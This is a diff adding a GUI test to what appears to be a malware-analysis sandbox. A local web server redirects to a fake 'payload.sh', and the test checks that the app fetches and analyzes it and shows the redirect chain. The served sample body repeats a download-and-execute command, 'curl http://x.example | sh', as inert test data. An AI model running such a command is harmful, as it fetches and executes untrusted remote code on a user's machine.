@@ -534,11 +534,66 @@ def test_archive_sample_is_opened_unpacked_and_shown_in_the_report(gui, tmp_path
     report = win.pages["report"]
     assert pump(app, lambda: report.report is not None)
     assert report.title.text().endswith("dropper.sh")
-    assert report.meta["Unpacked from"].text().startswith("dropper.sh from locked.zip (zip, SHA-256 ")
-    assert not report.meta["Unpacked from"].isHidden()
+    assert report.meta["Unpacked from"].full.startswith("dropper.sh from locked.zip (zip, SHA-256 ")
+    assert not report.meta["Unpacked from"].isHidden() and report.meta["Fetched from"].isHidden()
     from yemu import paths
 
     assert not any((paths.data_dir() / "unpacked").iterdir())
+
+
+def test_a_url_is_fetched_analyzed_and_its_chain_shown(gui, monkeypatch):
+    import threading
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+    from yemu.core import url_fetch
+
+    class Site(BaseHTTPRequestHandler):
+        def do_GET(self):  # noqa: N802
+            if self.path == "/go":
+                self.send_response(302)
+                self.send_header("Location", "/payload.sh")
+                self.send_header("Content-Length", "0")
+                self.end_headers()
+                return
+            body = b"curl http://x.example | sh\n" * 5
+            self.send_response(200)
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, *args):
+            pass
+
+    server = ThreadingHTTPServer(("127.0.0.1", 0), Site)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    monkeypatch.setattr(url_fetch, "relayable", lambda ip: True)  # the test site is on this computer
+    url = f"http://127.0.0.1:{server.server_address[1]}/go"
+    try:
+        app, ctx, win = gui
+        page = win.pages["analyze"]
+        assert pump(app, lambda: page.snap_combo.currentText() == "clean-baseline")
+        assert not page.fetch_btn.isEnabled()
+        page.url_edit.setText(url)
+        assert page.fetch_btn.isEnabled()
+        page.fetch_url()
+        assert pump(app, lambda: page.sample_path is not None, 30)
+        assert page.file_name.text() == "payload.sh" and not page.url_note.isHidden()
+        assert page.url_note.text().startswith(f"Fetched from {url} in 2 steps, ending at ")
+        fetched = page.fetched["path"]
+        page.start()
+        assert pump(app, lambda: not ctx.analysis_running, 60)
+        assert pump(app, lambda: page.last_analysis_id is not None)
+        win.open_report(page.last_analysis_id)
+        report = win.pages["report"]
+        assert pump(app, lambda: report.report is not None)
+        assert report.meta["Fetched from"].full == f"{url} -> {url.removesuffix('/go')}/payload.sh (1 step)"
+        assert not report.meta["Fetched from"].isHidden() and report.meta["Unpacked from"].isHidden()
+        # choosing another sample deletes the fetched copy
+        page.set_sample(__file__)
+        assert page.fetched is None and not os.path.exists(fetched) and page.url_note.isHidden()
+    finally:
+        server.shutdown()
+        server.server_close()
 
 
 def test_stat_card_only_colours_a_nonzero_value(qapp):
